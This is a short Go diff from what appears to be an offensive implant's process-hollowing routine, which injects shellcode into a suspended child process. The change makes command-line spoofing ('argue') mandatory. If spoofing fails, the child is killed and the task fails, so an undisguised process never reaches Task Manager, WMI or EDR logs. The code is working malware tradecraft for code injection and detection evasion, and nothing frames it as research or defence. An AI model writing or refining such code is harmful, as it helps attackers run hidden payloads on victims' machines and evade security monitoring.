@@ -36,8 +36,16 @@ func hollowProcess(targetPath string, shellcode []byte) error {
 	// argue: apply while the child is still suspended. A disguised command line
 	// is what Task Manager/WMI/EDR record for this process; the real image still
 	// executes because CreateProcess already parsed the genuine arguments.
+	//
+	// A failure terminates the child and fails the task instead of continuing:
+	// an operator who set argue is relying on the disguise, and an undisguised
+	// child is the exact detection event they were avoiding. Reporting success
+	// here would be the "says it worked, nothing happened" shape.
 	if disguise := currentArgue(); disguise != "" {
-		_ = argueChildCommandLine(hProc, disguise)
+		if err := argueChildCommandLine(hProc, disguise); err != nil {
+			procTerminateProcess.Call(hProc, 1)
+			return fmt.Errorf("argue failed on %s, child terminated: %w", targetPath, err)
+		}
 	}
 
 	ntdll := syscall.NewLazyDLL("ntdll.dll")
